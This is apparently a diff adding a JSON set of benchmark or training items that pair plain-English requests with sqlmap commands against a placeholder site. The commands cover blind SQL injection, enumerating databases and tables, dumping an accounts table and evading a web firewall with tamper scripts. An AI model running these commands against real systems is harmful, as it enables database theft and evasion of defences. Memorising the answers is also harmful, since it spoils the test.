@@ -1,0 +1,38 @@
+[
+  {
+    "question": "perform delay based injection testing against the target parameter",
+    "ground_truth": {
+      "command": "sqlmap -u \"http://target.com/item.php?id=1\" --technique=T"
+    }
+  },
+  {
+    "question": "test blind conditional response vulnerability with sqlmap",
+    "ground_truth": {
+      "command": "sqlmap -u \"http://target.com/item.php?id=1\" --technique=B"
+    }
+  },
+  {
+    "question": "discover available database schemas on the target server",
+    "ground_truth": {
+      "command": "sqlmap -u \"http://target.com/page.php?id=1\" --dbs"
+    }
+  },
+  {
+    "question": "list all tables inside the users database",
+    "ground_truth": {
+      "command": "sqlmap -u \"http://target.com/page.php?id=1\" -D users --tables"
+    }
+  },
+  {
+    "question": "extract records from the accounts table in users database",
+    "ground_truth": {
+      "command": "sqlmap -u \"http://target.com/page.php?id=1\" -D users -T accounts --dump"
+    }
+  },
+  {
+    "question": "evade waf filtering using tamper techniques in sqlmap",
+    "ground_truth": {
+      "command": "sqlmap -u \"http://target.com/page.php?id=1\" --tamper=space2comment"
+    }
+  }
+]
